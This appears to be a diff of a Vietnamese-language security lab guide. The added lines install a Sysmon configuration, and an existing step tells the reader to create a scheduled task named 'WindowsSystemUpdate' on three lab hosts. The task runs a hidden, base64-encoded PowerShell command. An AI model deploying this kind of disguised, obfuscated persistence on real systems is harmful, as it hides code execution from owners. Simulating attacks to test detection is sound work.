@@ -1,3 +1,10 @@
+Invoke-WebRequest -Uri "https://githubusercontent.com" -OutFile "C:\sysmonconfig.xml"
+
+
+sysmon.exe -c "C:\sysmonconfig.xml"
+
+
+
 
 Trên DC-01/APP-01/WS-01, chạy lệnh: schtasks /create /tn "WindowsSystemUpdate" /tr "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoACQAZQBuAHYAOgBBAFAAUABEAEEAVABBACkA" /sc once /st 02:00 /f
 
